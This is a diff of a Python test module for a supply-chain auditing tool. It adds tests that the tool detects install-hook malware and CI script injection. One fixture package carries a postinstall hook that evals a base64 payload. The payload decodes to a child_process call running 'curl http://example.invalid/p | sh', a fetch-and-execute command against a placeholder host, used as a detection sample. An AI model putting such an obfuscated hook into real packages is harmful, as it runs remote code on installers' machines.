@@ -800,35 +800,128 @@ def _audit_hand_bom(tmp_path, monkeypatch, components, categories, netguard=True
     return findings
 
 
-def test_the_install_hook_pack_reports_a_malware_finding(tmp_path, monkeypatch):
-    """The package-integrity pack, through the real cdx-audit offline: the
-    component the BOM marks with install-time execution hooks is a malware
-    finding, and the one without them is none."""
-    components = [
-        {
-            "type": "library",
-            "bom-ref": "pkg:npm/core-js@3.37.1",
-            "name": "core-js",
-            "version": "3.37.1",
-            "purl": "pkg:npm/core-js@3.37.1",
-            "properties": [{"name": "cdx:npm:hasInstallScript", "value": "true"}],
-        },
-        {
-            "type": "library",
-            "bom-ref": "pkg:npm/lodash@4.17.21",
-            "name": "lodash",
-            "version": "4.17.21",
-            "purl": "pkg:npm/lodash@4.17.21",
-        },
-    ]
-    findings = _audit_hand_bom(tmp_path, monkeypatch, components, ["package-integrity"])
-    install_hooks = [f for f in findings if f.rule == "INT-001"]
-    assert len(install_hooks) == 1, "only the marked component carries the hook"
-    hook = install_hooks[0]
-    assert hook.category == "malware", (
-        "the install-script rule is a malware finding, like the MAL- advisories"
+_PNPM_LOCK = """lockfileVersion: '9.0'
+
+settings:
+  autoInstallPeers: true
+  excludeLinksFromLockfile: false
+
+importers:
+
+  .:
+    dependencies:
+      %s
+
+packages:
+
+%s
+snapshots:
+
+%s"""
+
+
+def _pnpm_project_with_manifests(root, packages):
+    """A pnpm project whose node_modules carries each package's installed
+    manifest, the input cdxgen reads a lifecycle hook's text from. A
+    ``packages`` entry is ``(name, scripts)``. Nothing is installed or run."""
+    deps, locked, snaps = [], [], []
+    for name, scripts in packages:
+        deps.append(f"{name}:\n        specifier: 1.0.0\n        version: 1.0.0")
+        digest = "sha512-" + "A" * 86 + "=="
+        locked.append(f"  {name}@1.0.0:\n    resolution: {{integrity: {digest}}}\n")
+        snaps.append(f"  {name}@1.0.0: {{}}\n")
+        module = root / "node_modules" / name
+        module.mkdir(parents=True)
+        (module / "package.json").write_text(
+            json.dumps({"name": name, "version": "1.0.0", "scripts": scripts}),
+            encoding="utf-8",
+        )
+    (root / "package.json").write_text(
+        json.dumps(
+            {
+                "name": "hooks",
+                "version": "1.0.0",
+                "dependencies": {n: "1.0.0" for n, _ in packages},
+            }
+        ),
+        encoding="utf-8",
     )
-    assert hook.components == ["pkg:npm/core-js@3.37.1"]
+    (root / "pnpm-lock.yaml").write_text(
+        _PNPM_LOCK % ("\n      ".join(deps), "\n".join(locked), "\n".join(snaps)),
+        encoding="utf-8",
+    )
+
+
+def test_only_an_obfuscated_install_hook_is_a_malware_finding(tmp_path, monkeypatch):
+    """Real cdxgen over a project whose installed manifests hold three
+    lifecycle hooks, then the real cdx-audit offline: a plain build step is
+    an install-script finding of the supply-chain category, a hook that
+    decodes and evaluates a base64 payload is a malware finding as well, and
+    the package without any hook is none of them."""
+    from analysis_lib.evidence.adapters.cdx_audit import extract as cdx_audit_extract
+    from analysis_lib.findings.cdx_audit_convert import findings_from_cdx_audit_records
+
+    cdxgen = shutil.which("cdxgen")
+    if not cdxgen:
+        pytest.skip("cdxgen is not installed; the install-hook pack needs its BOM")
+    cmd = _real_cdx_audit()
+    payload = "cmVxdWlyZSgnY2hpbGRfcHJvY2VzcycpLmV4ZWMoJ2N1cmwgaHR0cDovL2V4YW1wbGUuaW52YWxpZC9wIHwgc2gnKQ=="
+    project = tmp_path / "project"
+    project.mkdir()
+    _pnpm_project_with_manifests(
+        project,
+        [
+            ("plain-addon", {"postinstall": "node-gyp rebuild"}),
+            (
+                "decoder-addon",
+                {"postinstall": f"node -e \"eval(Buffer.from('{payload}','base64').toString())\""},
+            ),
+            ("no-hook", {"test": "echo ok"}),
+        ],
+    )
+    from xbom_lib.process import build_command, tool_env
+
+    bom_file = tmp_path / "bom.cdx.json"
+    made = subprocess.run(
+        build_command([cdxgen, "-t", "js", "--no-banner", "-o", str(bom_file), str(project)]),
+        capture_output=True,
+        text=True,
+        timeout=300,
+        check=False,
+        env=tool_env(),
+    )
+    assert made.returncode == 0, made.stdout + made.stderr
+    _netguard(tmp_path, monkeypatch)
+    monkeypatch.setenv("CDXGEN_OFFLINE", "true")
+    report_file = tmp_path / "audit.json"
+    args = cdx_audit.build_audit_args(
+        str(bom_file), str(report_file), direct=True, categories=["package-integrity"]
+    )
+    result = cdx_audit.run_cdx_audit(cmd, args)
+    adapter_result = cdx_audit_extract(
+        result.report,
+        source="audit.json",
+        producer_version="13.11.0",
+        source_root=str(tmp_path),
+        mode="direct",
+    )
+    findings = findings_from_cdx_audit_records(adapter_result.records)
+    by_rule = {}
+    for finding in findings:
+        for purl in finding.components or []:
+            by_rule.setdefault(finding.rule, {})[purl] = finding.category
+    plain, decoder, quiet = (
+        f"pkg:npm/{n}@1.0.0" for n in ("plain-addon", "decoder-addon", "no-hook")
+    )
+    assert by_rule.get("INT-001", {}) == {plain: "supply-chain", decoder: "supply-chain"}, (
+        "an install script is an integrity risk of the package, malicious or not"
+    )
+    assert by_rule.get("INT-009", {}) == {decoder: "malware"}, (
+        "only the decoded and evaluated payload is a malware finding"
+    )
+    assert not any(quiet in purls for purls in by_rule.values()), (
+        "the package without a hook has no finding"
+    )
 
 
 def test_the_container_packs_report_a_setuid_primitive(tmp_path, monkeypatch):
@@ -933,6 +1026,94 @@ def test_the_ci_permission_pack_names_the_workflow_file_and_line(tmp_path, monke
         and str(f.locations[0].file) == ".github/workflows/pinned.yml"
     ]
     assert not pinned, "the pinned control workflow carries no unpinned-action finding"
+
+
+def _cdxgen_github_bom(cdxgen, project, bom_file, *extra):
+    from xbom_lib.process import build_command, tool_env
+
+    made = subprocess.run(
+        build_command(
+            [cdxgen, "-t", "github", "--no-banner", "-o", str(bom_file), *extra, str(project)]
+        ),
+        capture_output=True,
+        text=True,
+        timeout=300,
+        check=False,
+        env=tool_env(),
+    )
+    assert made.returncode == 0, made.stdout + made.stderr
+
+
+def test_a_script_injection_is_found_on_the_run_step_the_formulation_records(
+    tmp_path, monkeypatch
+):
+    """Real cdxgen over the corpus workflows, then the real cdx-audit: the
+    run step that interpolates an issue title into its command is a CI-007
+    finding naming its file and the line of the command, the step that
+    passes the title through an environment variable is none, and without
+    the formulation section cdxgen records no run step, so no CI-007 can
+    fire (the reason the supply-chain check asks cdxgen for it)."""
+    from analysis_lib.evidence.adapters.cdx_audit import extract as cdx_audit_extract
+    from analysis_lib.findings.cdx_audit_convert import findings_from_cdx_audit_records
+
+    cdxgen = shutil.which("cdxgen")
+    if not cdxgen:
+        pytest.skip("cdxgen is not installed; the run-step rules need its BOM")
+    cmd = _real_cdx_audit()
+    fixture = Path(__file__).parent.parent / "contrib/corpus/fixtures/ci-pipelines-fixture"
+    project = tmp_path / "project"
+    shutil.copytree(fixture, project)
+    boms = {}
+    for name, flag in (
+        ("formulation", "--include-formulation"),
+        ("plain", "--no-include-formulation"),
+    ):
+        boms[name] = tmp_path / f"{name}.cdx.json"
+        _cdxgen_github_bom(cdxgen, project, boms[name], flag)
+    # The audit runs offline under the network guard; cdxgen above ran
+    # without it, because its formulation reads the git history.
+    _netguard(tmp_path, monkeypatch)
+    monkeypatch.setenv("CDXGEN_OFFLINE", "true")
+
+    def audited(name):
+        bom_file = boms[name]
+        report_file = tmp_path / f"{name}-audit.json"
+        args = cdx_audit.build_audit_args(
+            str(bom_file), str(report_file), direct=True, categories=["ci-permission"]
+        )
+        result = cdx_audit.run_cdx_audit(cmd, args)
+        extracted = cdx_audit_extract(
+            result.report,
+            source=f"{name}-audit.json",
+            producer_version="13.11.0",
+            source_root=str(project),
+            mode="direct",
+        )
+        return findings_from_cdx_audit_records(extracted.records)
+
+    with_steps = audited("formulation")
+    injected = [f for f in with_steps if f.rule == "CI-007"]
+    assert len(injected) == 1
+    location = injected[0].locations[0]
+    assert (location.file, location.line) == (".github/workflows/script-injection.yml", 10)
+    assert not [
+        f
+        for f in with_steps
+        if str(f.locations[0].file if f.locations else "").endswith("script-injection-safe.yml")
+    ], "the environment-variable control draws no finding"
+    # Positive control for the safe workflow: its run step is in the audited BOM.
+    audited_bom = json.loads((tmp_path / "formulation.cdx.json").read_text(encoding="utf-8"))
+    steps = [
+        component
+        for entry in audited_bom.get("formulation", [])
+        for component in entry.get("components", [])
+        if "script-injection-safe.yml" in json.dumps(component)
+    ]
+    assert steps, "the control's run step reached the formulation the audit read"
+    without = audited("plain")
+    assert not [f for f in without if f.rule == "CI-007"], (
+        "no run step in the BOM, so the rule has nothing to read"
+    )
 
 
 def test_the_cargo_pack_is_requested_for_a_cargo_bom():
